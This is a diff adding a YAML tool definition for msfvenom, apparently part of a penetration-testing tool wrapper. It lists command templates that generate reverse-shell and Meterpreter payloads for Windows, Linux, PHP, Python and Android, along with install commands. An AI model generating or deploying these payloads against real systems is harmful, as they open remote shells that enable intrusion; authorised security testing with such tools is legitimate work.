@@ -1,0 +1,19 @@
+name: msfvenom
+description: Metasploit payload generator
+author: rapid7
+category: exploit
+default_cmd: msfvenom -p linux/x64/shell_reverse_tcp LHOST={target} LPORT=4444 -f
+  elf -o {output}
+commands:
+  windows: msfvenom -p windows/x64/shell_reverse_tcp LHOST={target} LPORT=4444 -f
+    exe -o {output}
+  linux: msfvenom -p linux/x64/shell_reverse_tcp LHOST={target} LPORT=4444 -f elf
+    -o {output}
+  php: msfvenom -p php/reverse_php LHOST={target} LPORT=4444 -o {output}
+  python: msfvenom -p python/shell_reverse_tcp LHOST={target} LPORT=4444 -o {output}
+  apk: msfvenom -p android/meterpreter/reverse_tcp LHOST={target} LPORT=4444 -o {output}
+tools:
+- msfvenom
+install:
+  apt: apt install -y metasploit-framework
+  brew: brew install metasploit
